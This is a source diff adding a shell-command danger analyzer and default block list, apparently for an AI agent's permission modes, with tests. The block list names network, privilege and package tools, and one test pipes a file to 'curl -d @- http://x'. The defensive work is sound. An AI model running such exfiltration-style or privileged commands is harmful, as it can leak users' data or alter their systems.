@@ -349,6 +349,7 @@ priv fn resolve_wrappers(words: Vec<str>) -> ResolvedArgv {
             }
             if base == "env" && tok.contains("=") {
                 result.assigns = true
+                if (try tok.find("=")) is .Ok(eq) && lookup_var(tok[0..eq].clone()) { result.opaque = true }
                 idx += 1
                 continue
             }
@@ -763,4 +764,531 @@ test "upstream safe shell covers remaining upstream denied examples" {
     assert !upstream_safe_shell(r"git log --text\conv")
     assert !upstream_safe_shell(r"date --se\t 2020-01-01")
     assert !upstream_safe_shell(r#"git diff "--ext\-diff""#)
+}
+
+priv struct BlockToken {
+    text: str = "",
+    kind: u64 = 0,
+    dynamic: bool = false,
+}
+
+priv struct BlockLex {
+    tokens: Vec<BlockToken> = [],
+    inners: Vec<str> = [],
+    valid: bool = true,
+}
+
+priv fn push_block_word(mut tokens: Vec<BlockToken>, mut current: str, mut started: bool, mut dynamic: bool) {
+    if started {
+        tokens.push(BlockToken { text: current.clone(), kind: TOK_WORD, dynamic })
+        current = ""
+        started = false
+        dynamic = false
+    }
+}
+
+priv fn extract_substitution(command: str, start: u64, closer: u8) -> u64 {
+    // Return the byte just after the balanced closer. This scanner is only a
+    // conservative static analyzer input; it treats quote bodies as opaque and
+    // never executes anything.
+    let depth = 1u64
+    let i = start
+    let quote: u8 = 0u8
+    while i < command.len() {
+        let b = command.byte(i)
+        if quote != 0u8 {
+            if b == quote { quote = 0u8 }
+            i += 1
+            continue
+        }
+        if b == '\'' || b == '"' {
+            quote = b
+            i += 1
+            continue
+        }
+        if b == '\\' {
+            i += 2
+            continue
+        }
+        if closer == ')' && b == '(' { depth += 1 }
+        if b == closer {
+            depth -= 1
+            i += 1
+            if depth == 0u64 { return i }
+            continue
+        }
+        i += 1
+    }
+    command.len()
+}
+
+/// Lex for danger analysis. Unlike the safe-command lexer, shell quoting and
+/// backslashes are flattened because expansion does that before execution;
+/// substitution bodies are retained separately and scanned recursively.
+priv fn lex_block_shell(command: str) -> BlockLex {
+    let tokens: Vec<BlockToken> = []
+    let inners: Vec<str> = []
+    let current = ""
+    let started = false
+    let dynamic = false
+    let valid = true
+    let i: u64 = 0
+    while i < command.len() {
+        let b = command.byte(i)
+        if ascii_space(b) {
+            push_block_word(mut tokens, mut current, mut started, mut dynamic)
+            i += 1
+            continue
+        }
+        if b == '#' && !started {
+            while i < command.len() && command.byte(i) != '\n' { i += 1 }
+            continue
+        }
+        if b == '\n' || b == ';' {
+            push_block_word(mut tokens, mut current, mut started, mut dynamic)
+            tokens.push(BlockToken { text: if b == '\n' { "\n" } else { ";" }, kind: TOK_SEP })
+            i += 1
+            continue
+        }
+        if b == '&' {
+            push_block_word(mut tokens, mut current, mut started, mut dynamic)
+            if i + 1 < command.len() && command.byte(i + 1) == '&' {
+                tokens.push(BlockToken { text: "&&", kind: TOK_SEP })
+                i += 2
+            } else {
+                tokens.push(BlockToken { text: "&", kind: TOK_SEP })
+                i += 1
+            }
+            continue
+        }
+        if b == '|' {
+            push_block_word(mut tokens, mut current, mut started, mut dynamic)
+            if i + 1 < command.len() && command.byte(i + 1) == '|' {
+                tokens.push(BlockToken { text: "||", kind: TOK_SEP })
+                i += 2
+            } else if i + 1 < command.len() && command.byte(i + 1) == '&' {
+                tokens.push(BlockToken { text: "|&", kind: TOK_SEP })
+                i += 2
+            } else {
+                tokens.push(BlockToken { text: "|", kind: TOK_SEP })
+                i += 1
+            }
+            continue
+        }
+        if b == '<' || b == '>' {
+            push_block_word(mut tokens, mut current, mut started, mut dynamic)
+            if i + 1 < command.len() && command.byte(i + 1) == '(' {
+                let end = extract_substitution(command, i + 2, ')')
+                inners.push(command[i + 2..if end > i + 2 { end - 1 } else { end }].clone())
+                dynamic = true
+                started = true
+                i = end
+            } else {
+                tokens.push(BlockToken { text: "redirect", kind: TOK_REDIRECT })
+                i += 1
+                if i < command.len() && command.byte(i) == b { i += 1 }
+            }
+            continue
+        }
+        if b == '(' {
+            push_block_word(mut tokens, mut current, mut started, mut dynamic)
+            tokens.push(BlockToken { text: "(", kind: TOK_LPAREN })
+            i += 1
+            continue
+        }
+        if b == ')' {
+            push_block_word(mut tokens, mut current, mut started, mut dynamic)
+            tokens.push(BlockToken { text: ")", kind: TOK_RPAREN })
+            i += 1
+            continue
+        }
+        if b == '\'' {
+            i += 1
+            let closed = false
+            while i < command.len() {
+                let c = command.byte(i)
+                if c == '\'' {
+                    closed = true
+                    i += 1
+                    break
+                }
+                i = push_command_char(mut current, command, i)
+            }
+            if !closed { valid = false }
+            started = true
+            continue
+        }
+        if b == '"' {
+            i += 1
+            let closed = false
+            while i < command.len() {
+                let c = command.byte(i)
+                if c == '"' {
+                    closed = true
+                    i += 1
+                    break
+                }
+                if c == '$' && i + 1 < command.len() && command.byte(i + 1) == '(' {
+                    let end = extract_substitution(command, i + 2, ')')
+                    inners.push(command[i + 2..if end > i + 2 { end - 1 } else { end }].clone())
+                    dynamic = true
+                    i = end
+                    continue
+                }
+                if c == '`' {
+                    let end = extract_substitution(command, i + 1, '`')
+                    inners.push(command[i + 1..if end > i + 1 { end - 1 } else { end }].clone())
+                    dynamic = true
+                    i = end
+                    continue
+                }
+                if c == '$' { dynamic = true }
+                if c == '\\' && i + 1 < command.len() {
+                    i += 1
+                }
+                i = push_command_char(mut current, command, i)
+            }
+            if !closed { valid = false }
+            started = true
+            continue
+        }
+        if b == '$' {
+            dynamic = true
+            started = true
+            if i + 1 < command.len() && command.byte(i + 1) == '(' {
+                let end = extract_substitution(command, i + 2, ')')
+                inners.push(command[i + 2..if end > i + 2 { end - 1 } else { end }].clone())
+                i = end
+            } else {
+                i += 1
+                while i < command.len() {
+                    let c = command.byte(i)
+                    if !(c == '_' || (c >= 'A' && c <= 'Z') || (c >= 'a' && c <= 'z') || (c >= '0' && c <= '9') || c == '{' || c == '}') { break }
+                    i += 1
+                }
+            }
+            continue
+        }
+        if b == '`' {
+            dynamic = true
+            started = true
+            let end = extract_substitution(command, i + 1, '`')
+            inners.push(command[i + 1..if end > i + 1 { end - 1 } else { end }].clone())
+            i = end
+            continue
+        }
+        if b == '\\' && i + 1 < command.len() {
+            // Expansion strips the escape before the command name is matched.
+            i += 1
+            i = push_command_char(mut current, command, i)
+            started = true
+            continue
+        }
+        started = true
+        i = push_command_char(mut current, command, i)
+    }
+    push_block_word(mut tokens, mut current, mut started, mut dynamic)
+    BlockLex { tokens, inners, valid }
+}
+
+pub fn default_blocked_commands() -> Vec<str> {
+    [
+        "alias", "aria2c", "axel", "chrome", "curl", "curlie", "firefox", "http-prompt", "httpie", "links", "lynx", "nc", "safari", "scp", "ssh", "telnet", "w3m", "wget", "xh",
+        "doas", "su", "sudo",
+        "env", "eval", "nohup", "xargs",
+        "apk", "apt", "apt-cache", "apt-get", "dnf", "dpkg", "emerge", "home-manager", "makepkg", "opkg", "pacman", "paru", "pkg", "pkg_add", "pkg_delete", "portage", "rpm", "yay", "yum", "zypper",
+        "at", "batch", "chkconfig", "crontab", "fdisk", "mkfs", "mount", "parted", "service", "systemctl", "umount",
+        "firewall-cmd", "ifconfig", "ip", "iptables", "netstat", "pfctl", "route", "ufw",
+    ]
+}
+
+priv fn normalize_block_command(word: str) -> str {
+    let trimmed = word.trim().lower()
+    let base = std.path.file_name(trimmed) ?? trimmed
+    if base.ends_with(".exe") || base.ends_with(".bat") || base.ends_with(".cmd") { return base[..base.len() - 4].clone() }
+    base
+}
+
+priv fn split_rule_args(parts: Vec<str>) -> Vec<str> {
+    let positional: Vec<str> = []
+    let end_flags = false
+    for part in parts {
+        if end_flags || part == "-" || !part.starts_with("-") {
+            positional.push(part.clone())
+            continue
+        }
+        if part == "--" { end_flags = true }
+    }
+    positional
+}
+
+priv fn rule_flag_present(flag: str, args: Vec<str>) -> bool {
+    for arg in args {
+        if arg == "--" { break }
+        if !is_flag_token(arg) { continue }
+        let name = flag_name(arg)
+        if name == flag { return true }
+        if !name.starts_with("--") && !flag.starts_with("--") && flag.len() == 2 && name.len() > 2 {
+            for i in 1..name.len() {
+                if name.byte(i) == flag.byte(1) { return true }
+            }
+        }
+    }
+    false
+}
+
+priv fn argument_rule_matches(args: Vec<str>, command: str, required_positional: Vec<str>, required_flags: Vec<str>) -> bool {
+    if args.len() == 0 || normalize_block_command(args[0]) != command { return false }
+    let positional = split_rule_args(vec_tail(args, 1))
+    if positional.len() < required_positional.len() { return false }
+    for i in 0..required_positional.len() {
+        if positional[i] != required_positional[i] { return false }
+    }
+    for flag in required_flags {
+        if !rule_flag_present(flag, vec_tail(args, 1)) { return false }
+    }
+    true
+}
+
+priv fn argument_rule_name(args: Vec<str>) -> Option<str> {
+    if argument_rule_matches(args, "apk", ["add"], []) { return .Some("apk") }
+    if argument_rule_matches(args, "apt", ["install"], []) { return .Some("apt") }
+    if argument_rule_matches(args, "apt-get", ["install"], []) { return .Some("apt-get") }
+    if argument_rule_matches(args, "dnf", ["install"], []) { return .Some("dnf") }
+    if argument_rule_matches(args, "pkg", ["install"], []) { return .Some("pkg") }
+    if argument_rule_matches(args, "yum", ["install"], []) { return .Some("yum") }
+    if argument_rule_matches(args, "zypper", ["install"], []) { return .Some("zypper") }
+    if argument_rule_matches(args, "brew", ["install"], []) { return .Some("brew") }
+    if argument_rule_matches(args, "cargo", ["install"], []) { return .Some("cargo") }
+    if argument_rule_matches(args, "gem", ["install"], []) { return .Some("gem") }
+    if argument_rule_matches(args, "go", ["install"], []) { return .Some("go") }
+    if argument_rule_matches(args, "pacman", [], ["-S"]) { return .Some("pacman") }
+    if argument_rule_matches(args, "npm", ["install"], ["--global"]) || argument_rule_matches(args, "npm", ["install"], ["-g"]) { return .Some("npm") }
+    if argument_rule_matches(args, "pip", ["install"], ["--user"]) || argument_rule_matches(args, "pip3", ["install"], ["--user"]) { return .Some(normalize_block_command(args[0])) }
+    if argument_rule_matches(args, "pnpm", ["add"], ["--global"]) || argument_rule_matches(args, "pnpm", ["add"], ["-g"]) { return .Some("pnpm") }
+    if argument_rule_matches(args, "yarn", ["global", "add"], []) { return .Some("yarn") }
+    if argument_rule_matches(args, "go", ["test"], ["-exec"]) { return .Some("go") }
+    .None
+}
+
+pub struct ShellCommandCheck {
+    pub matched: bool = false,
+    pub hidden: bool = false,
+    pub reason: str = "",
+    pub names: Vec<str> = [],
+    pub wrapper_name: str = "",
+    pub wrapper_by_path_only: bool = false,
+}
+
+priv fn merge_check(mut into: ShellCommandCheck, sub: ShellCommandCheck) {
+    for name in sub.names {
+        if !into.names.contains(name) { into.names.push(name.clone()) }
+    }
+    if into.wrapper_name.is_empty() && !sub.wrapper_name.is_empty() {
+        into.wrapper_name = sub.wrapper_name.clone()
+        into.wrapper_by_path_only = sub.wrapper_by_path_only
+    }
+    into.hidden = into.hidden || (into.names.len() == 0 && sub.hidden)
+    into.matched = into.names.len() > 0 || !into.wrapper_name.is_empty()
+}
+
+priv fn shell_script_body(args: Vec<str>) -> Option<str> {
+    if args.len() == 0 { return .None }
+    let base = normalize_block_command(args[0])
+    if base == "eval" {
+        if args.len() < 2 { return .None }
+        return .Some(std.text.join(vec_tail(args, 1), " "))
+    }
+    if !(base == "sh" || base == "bash" || base == "zsh" || base == "dash" || base == "ksh" || base == "mksh" || base == "csh" || base == "tcsh" || base == "fish") { return .None }
+    for i in 1..args.len() {
+        let arg = args[i].clone()
+        if arg.len() < 2 || arg.byte(0) != '-' || arg.starts_with("--") { continue }
+        if !arg[1..arg.len()].contains("c") { continue }
+        let next = i + 1
+        if next < args.len() && args[next] == "--" { next += 1 }
+        if next < args.len() { return .Some(args[next].clone()) }
+    }
+    .None
+}
+
+priv fn wrapper_path_only(args: Vec<str>) -> bool {
+    if args.len() == 0 || !path_qualified(args[0]) { return false }
+    for i in 1..args.len() {
+        if is_flag_token(args[i]) || args[i].contains("=") { return false }
+    }
+    true
+}
+
+priv fn analyze_block_invocation(args: Vec<str>, first_dynamic: bool, depth: u64) -> ShellCommandCheck {
+    let check = ShellCommandCheck {}
+    if args.len() == 0 || depth > 16u64 { return check }
+    let resolved = resolve_wrappers(args)
+    if resolved.opaque {
+        check.hidden = true
+        check.matched = true
+        check.wrapper_name = normalize_block_command(args[0])
+        check.wrapper_by_path_only = wrapper_path_only(args)
+    }
+    let inner = if resolved.argv.len() > 0 { resolved.argv.clone() } else { args.clone() }
+    let program = normalize_block_command(inner[0])
+    if default_blocked_commands().contains(program) {
+        if !check.names.contains(program) { check.names.push(program.clone()) }
+        check.matched = true
+    }
+    if argument_rule_name(inner) is .Some(rule_name) {
+        if !check.names.contains(rule_name) { check.names.push(rule_name.clone()) }
+        check.matched = true
+    }
+    if shell_script_body(inner) is .Some(body) {
+        merge_check(mut check, analyze_block_command_depth(body, depth + 1))
+    }
+    check
+}
+
+pub fn analyze_block_command_depth(command: str, depth: u64) -> ShellCommandCheck {
+    let result = ShellCommandCheck {}
+    if depth > 16u64 { return result }
+    let lexed = lex_block_shell(command)
+    if !lexed.valid { return result }
+    let current: Vec<BlockToken> = []
+    let at_command = true
+    let skip_next = false
+    for token in lexed.tokens {
+        if token.kind == TOK_REDIRECT {
+            if current.len() > 0 {
+                let words: Vec<str> = []
+                let dynamic_first = current.len() > 0 && current[0].dynamic
+                for part in current { words.push(part.text.clone()) }
+                merge_check(mut result, analyze_block_invocation(words, dynamic_first, depth))
+                current = []
+            }
+            skip_next = true
+            continue
+        }
+        if token.kind == TOK_SEP || token.kind == TOK_LPAREN {
+            if current.len() > 0 {
+                let words: Vec<str> = []
+                let dynamic_first = current.len() > 0 && current[0].dynamic
+                for part in current { words.push(part.text.clone()) }
+                merge_check(mut result, analyze_block_invocation(words, dynamic_first, depth))
+                current = []
+            }
+            at_command = true
+            skip_next = false
+            continue
+        }
+        if token.kind == TOK_RPAREN {
+            if current.len() > 0 {
+                let words: Vec<str> = []
+                let dynamic_first = current.len() > 0 && current[0].dynamic
+                for part in current { words.push(part.text.clone()) }
+                merge_check(mut result, analyze_block_invocation(words, dynamic_first, depth))
+                current = []
+            }
+            at_command = false
+            continue
+        }
+        if token.kind != TOK_WORD { continue }
+        if skip_next {
+            skip_next = false
+            continue
+        }
+        if at_command && is_assignment_word(token.text) { continue }
+        if at_command && token.text == "time" { continue }
+        current.push(token.clone())
+        at_command = false
+    }
+    if current.len() > 0 {
+        let words: Vec<str> = []
+        let dynamic_first = current.len() > 0 && current[0].dynamic
+        for part in current { words.push(part.text.clone()) }
+        merge_check(mut result, analyze_block_invocation(words, dynamic_first, depth))
+    }
+    for inner in lexed.inners {
+        merge_check(mut result, analyze_block_command_depth(inner, depth + 1))
+    }
+    if result.names.len() > 0 {
+        let reason = std.text.join(result.names, ", ")
+        if !result.wrapper_name.is_empty() {
+            reason.push("; ${result.wrapper_name} hides the command it runs")
+        }
+        result.reason = reason
+        result.hidden = false
+    } else if !result.wrapper_name.is_empty() {
+        result.reason = "${result.wrapper_name} hides the command it runs"
+        result.hidden = true
+    }
+    result.matched = result.names.len() > 0 || !result.wrapper_name.is_empty()
+    result
+}
+
+pub fn analyze_block_command(command: str) -> ShellCommandCheck {
+    analyze_block_command_depth(command, 0)
+}
+
+pub fn shell_check_blocked_sentence(check: ShellCommandCheck) -> str {
+    if check.names.len() == 0 { return check.reason.clone() }
+    let sentence = if check.names.len() == 1 {
+        "${check.names[0]} is a dangerous command"
+    } else {
+        "${std.text.join(check.names, ", ")} are dangerous commands"
+    }
+    if !check.wrapper_name.is_empty() {
+        sentence.push("; ${check.wrapper_name} hides the command it runs")
+    }
+    sentence
+}
+
+pub fn upstream_yolo_blocked_message(command: str) -> str {
+    let check = analyze_block_command(command)
+    let fix = ""
+    let unblockable: Vec<str> = []
+    for name in check.names {
+        if default_blocked_commands().contains(name) { unblockable.push(name.clone()) }
+    }
+    if unblockable.len() > 0 {
+        fix.push(", or drop it from the block list with `permissions unblock ${std.text.join(unblockable, " ")}`")
+    }
+    let by_path = check.names.len() == 0 && check.wrapper_by_path_only
+    let hides = !check.wrapper_name.is_empty() && !check.wrapper_by_path_only
+    if by_path { fix.push(", or call the wrapper by its bare name instead of a path") }
+    if hides || (check.hidden && check.wrapper_name.is_empty()) { fix.push(", or run the command without the wrapper") }
+    "blocked: ${shell_check_blocked_sentence(check)}, and yolo mode blocks dangerous commands without asking. Tell the user: they can switch to normal mode to be asked about it or use sysadmin mode to allow it$fix."
+}
+
+test "upstream dangerous command analysis covers names wrappers and substitutions" {
+    assert analyze_block_command("curl x").matched
+    assert analyze_block_command("curl x").reason == "curl"
+    assert analyze_block_command("curl x; wget y").reason == "curl, wget"
+    assert analyze_block_command("echo curl x").reason == ""
+    assert analyze_block_command("cat file | curl -d @- http://x").names.contains("curl")
+    assert analyze_block_command("echo hi && sudo reboot").names.contains("sudo")
+    assert analyze_block_command("timeout 5 curl x").names.contains("curl")
+    assert analyze_block_command("env X=1 curl x").names.contains("curl")
+    assert analyze_block_command("env -i git status").hidden
+    assert analyze_block_command("nice -5 ls").reason == "nice hides the command it runs"
+    assert analyze_block_command("echo \"$(curl --version)\"").names.contains("curl")
+    assert analyze_block_command("echo `curl --version`").names.contains("curl")
+    assert analyze_block_command("cat <(curl x)").names.contains("curl")
+    assert analyze_block_command("sh -c 'echo curl'").reason == ""
+    assert analyze_block_command("sh -c 'curl x'").names.contains("curl")
+    assert analyze_block_command("npm install -g x").names.contains("npm")
+    assert !analyze_block_command("npm install x").matched
+    assert analyze_block_command("go test -exec ./x ./...").names.contains("go")
+    assert !analyze_block_command("go test ./...").matched
+}
+
+test "upstream yolo blocked messages compose exact remediation" {
+    assert upstream_yolo_blocked_message("curl x").contains("blocked: curl is a dangerous command")
+    assert upstream_yolo_blocked_message("curl x").contains("`permissions unblock curl`")
+    assert upstream_yolo_blocked_message("curl x; wget y").contains("curl, wget are dangerous commands")
+    assert upstream_yolo_blocked_message("curl x; wget y").contains("`permissions unblock curl wget`")
+    assert upstream_yolo_blocked_message("npm install -g x").contains("npm is a dangerous command")
+    assert !upstream_yolo_blocked_message("npm install -g x").contains("permissions unblock")
+    assert upstream_yolo_blocked_message("nice -5 ls").contains("nice hides the command it runs")
+    assert upstream_yolo_blocked_message("nice -5 ls").contains("run the command without the wrapper")
+    assert upstream_yolo_blocked_message("/usr/bin/env git status").contains("call the wrapper by its bare name")
+    assert upstream_yolo_blocked_message("/usr/bin/env -i git status").contains("run the command without the wrapper")
+    assert upstream_yolo_blocked_message("/usr/bin/nice curl x").contains("curl is a dangerous command; nice hides")
+    assert !upstream_yolo_blocked_message("/usr/bin/nice curl x").contains("bare name")
 }
